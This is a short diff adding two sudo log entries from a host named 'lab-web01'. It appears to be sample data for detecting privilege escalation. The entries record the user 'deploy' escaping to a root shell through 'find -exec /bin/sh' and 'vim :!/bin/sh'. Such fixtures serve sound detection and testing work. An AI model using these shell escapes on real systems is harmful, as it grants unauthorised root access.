@@ -1,0 +1,2 @@
+Dec 28 10:00:00 lab-web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh ;
+Dec 28 10:00:09 lab-web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/vim -c :!/bin/sh
